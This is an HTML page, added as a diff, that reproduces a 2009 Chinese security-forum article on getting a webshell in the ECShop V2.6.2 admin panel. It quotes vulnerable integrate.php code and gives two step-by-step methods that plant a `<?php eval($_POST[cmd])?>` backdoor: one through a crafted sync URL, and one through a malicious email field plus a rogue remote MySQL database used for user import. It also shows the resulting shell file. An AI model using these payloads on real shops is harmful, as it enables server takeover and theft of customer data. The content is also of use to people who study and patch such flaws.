@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECShop_V2.6.2后台获取webshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECShop_V2.6.2后台获取webshell</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2009-08-17 05:16:34
+
+<br>
+
+浏览：4448
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECShop_V2.6.2后台获取webshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2009-08-17 05:16:34</span>
+<span class="meta_comments"><a href="articles-1320.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">4448</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近风声紧，暂时不写新文章，拿两篇几个月前的老文章凑凑数。注意此篇文章区别于之前我发出的拿shell的办法：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fblog%2Findex.php%2Farchives%2F42" target="_blank">http://www.oldjun.com/blog/index.php/archives/42</a><br>
+<br>
+原创作者：oldjun<br>
+文章来源：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2F" target="_blank">http://www.oldjun.com/</a><br>
+注：本文已经发表在《黑客防线》2009年05期<br>
+<br>
+ECShop网店系统是一套免费开源的网上商店软件，无论在稳定性、代码优化、运行效率、负载能力、安全等级、功能可操控性和权限严密性等方面都居国内外同类产品领先地位。ECShop网店系统只专注于网上商店软件的开发，因为专注所以专业，已成功为数以万计的企业和个人用户提供完美网上开店解决方案，成为目前国内最受欢迎的网上购物软件之一。ECShop前段时间暴了个注入漏洞，但进了后台后怎么获取webshell，网上没有提及。<br>
+<br>
+研究了一下，ECShop后台能写入的文件不多，经过仔细筛选，我看中了integrate.php这个文件，并发现几处能利用的地方：<br>
+<br>
+一、&nbsp; &nbsp; &nbsp; &nbsp; ECShop&lt;=V2.6.2后台直接写shell：<div id="code0"><pre><code class="php">if ($_REQUEST['act'] == 'sync')<br>
+{<br>
+&nbsp; &nbsp; ......<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$del_list = $db-&gt;getCol($sql);//$del_list未初始化，文章来源：[url]http://www.oldjun.com/[/url]<br>
+&nbsp;&nbsp;......<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$rename_list = $db-&gt;getAll($sql);//$rename_list未初始化，文章来源：[url]http://www.oldjun.com/[/url]<br>
+&nbsp;&nbsp;......<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ignore_list = $db-&gt;getCol($sql);//$ignore_list未初始化，文章来源：[url]http://www.oldjun.com/[/url]<br>
+&nbsp; &nbsp;......<br>
+&nbsp; &nbsp; $fp = @fopen(ROOT_PATH . DATA_DIR . '/integrate_' . $_SESSION['code'] . '_log.php', 'wb');<br>
+&nbsp; &nbsp; $log = '';<br>
+&nbsp; &nbsp; if (isset($del_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$del_list=' . var_export($del_list,true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (isset($rename_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$rename_list=' . var_export($rename_list, true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if (isset($ignore_list))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$log .= '$ignore_list=' . var_export($ignore_list, true) . ';';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; //未做过滤，直接写log，文章来源：[url]http://www.oldjun.com/[/url]<br>
+&nbsp; &nbsp;fwrite($fp, $log);<br>
+&nbsp; &nbsp; fclose($fp);<br>
+&nbsp; &nbsp;……<br>
+}</code></pre></div>这个我在博客发过了简单略过，利用方法：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.xxx.com%2Fadmin%2Fintegrate.php%3Fact%3Dsync%26amp%3Bdel_list%3D" target="_blank">http://www.xxx.com/admin/integrate.php?act=sync&amp;del_list=</a>&lt;?php%20eval($_POST[cmd])?&gt;<br>
+<br>
+二、&nbsp; &nbsp; &nbsp; &nbsp; ECShop_V2.6.2后台获取webshell（只限最新版本）：<br>
+<br>
+还是integrate.php这个文件，新更新的版本多了个import_user的act，于是依靠它咱也可以直接获取shell：<div id="code1"><pre><code class="php">if ($_REQUEST['act'] == 'import_user')<br>
+{<br>
+&nbsp; &nbsp; $cfg = $_SESSION['cfg'];<br>
+&nbsp; &nbsp; include_once(ROOT_PATH . 'includes/cls_json.php');<br>
+&nbsp; &nbsp; $ucdb = new cls_mysql($cfg['db_host'], $cfg['db_user'], $cfg['db_pass'], $cfg['db_name'], $cfg['db_charset']);<br>
+&nbsp; &nbsp; $json = new JSON();<br>
+&nbsp; &nbsp; $result = array('error' =&gt; 0, 'message' =&gt; '');<br>
+&nbsp; &nbsp; $query = $db-&gt;query("SHOW TABLE STATUS LIKE '" . $GLOBALS['prefix'] . 'users' . "'");<br>
+&nbsp; &nbsp; $data = $db-&gt;fetch_array($query);<br>
+&nbsp; &nbsp; if($data["Auto_increment"]) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$maxuid = $data["Auto_increment"] - 1;<br>
+&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$maxuid = 0;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $merge_method = intval($_POST['merge']);<br>
+&nbsp; &nbsp; $merge_uid = array();<br>
+&nbsp; &nbsp; $uc_uid = array();<br>
+&nbsp; &nbsp; $repeat_user = array();<br>
+<br>
+……<br>
+<br>
+&nbsp; &nbsp; foreach ($truncate_user_table as $table)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$db-&gt;query("TRUNCATE TABLE " . $ecs-&gt;table($table));<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; // 保存重复的用户信息，文章来源：[url]http://www.oldjun.com/[/url]<br>
+&nbsp; &nbsp; if (!empty($repeat_user))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;@file_put_contents(ROOT_PATH . 'data/repeat_user.php', $json-&gt;encode($repeat_user));<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $result['error'] = 0;<br>
+&nbsp; &nbsp; $result['message'] = $_LANG['import_user_success'];<br>
+&nbsp; &nbsp; die($json-&gt;encode($result));<br>
+}</code></pre></div>这边有个直接写文件，貌似没过滤，而当我尝试了好久以后，发现这个act好像没有用到，但不管有没有用到，只要存在，我们就有利用的办法。如下是获取shell的步骤：<br>
+<br>
+1.&nbsp; &nbsp; &nbsp; &nbsp; 注册一个用户，为oldjun，后台把email改为&lt;?php eval($_POST[cmd])?&gt;：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705112351fd87b158699bcb94.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705112351fd87b158699bcb94.jpeg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+由于有js判断email是否合法，改之前先关掉本地的js脚本执行。<br>
+<br>
+2.&nbsp; &nbsp; &nbsp; &nbsp; 找一个可以远程连接的mysql，建一个数据库，里面复制dz6的表，或者只复制cdb_members表就行了，phpmyadmin里将表名改成members（也可以不修改，但需要伪造表单，所以还是修改了方便），并给这个表增加一个salt字段：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705112351ce520822fb5265b1.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705112351ce520822fb5265b1.jpeg" class="size-full visible animated" width="405px"></a></div><br>
+<br>
+在里面增加一个oldjun帐户，随便填，只要用户名是oldjun即可以。<br>
+<br>
+3.&nbsp; &nbsp; &nbsp; &nbsp; 选择ECSHOP 后台管理中心中的用户整合，选择Discuz! 5.5/6.0后面的安装：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705112351650789f6efe0deb3.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705112351650789f6efe0deb3.jpeg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+完了填上正确的配置资料（即上面的可以远程连接的数据库），点击下一步。<br>
+<br>
+4.&nbsp; &nbsp; &nbsp; &nbsp; 浏览器新选项卡中打开（需要读session，所以要在新选项卡中打开，否则会提示mysql连接错误）：<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8080/ecshop/admin/integrate.php?act=import_user</a><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/1705112351b948a140dfaa408c.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/1705112351b948a140dfaa408c.jpeg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+OK，shell成功获取到！<br>
+<br>
+打开：<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8080/ecshop/data/repeat_user.php</a>，就是你的shell了，看看内容：<br>
+<br>
+[{"user_id":"2","email":"&lt;?php eval($_POST[cmd])?&gt;","user_name":"oldjun","password":"oldjun","question":"","answer":"","sex":"0","birthday":"1949-01-01","user_money":"0.00","frozen_money":"0.00","pay_points":"0","rank_points":"0","address_id":"0","reg_time":"0","last_login":"0","last_time":"0000-00-00 00:00:00","last_ip":"","visit_count":"0","user_rank":"0","is_special":"0","salt":"0","parent_id":"0","flag":"0","alias":"","msn":"","qq":"","office_phone":"","home_phone":"","mobile_phone":"","is_validated":"0","credit_line":"0.00","username":"oldjun"}]<br>
+<br>
+Php小马已经存在，再测试下：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/170511235103c2270f79875e0a.jpeg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/170511235103c2270f79875e0a.jpeg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+以上两个方法用于magic_quotes_gpc 为on的情况下，其中前者只能用在register_globals为on的前提下，如果register_globals为off请通过数据库构造数据；如果magic_quotes_gpc 为off，可以直接通过修改language文件（edit_languages.php）获取shell；另外，还可以通过修改模板文件获取shell，如果有疑问，请与我联系。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
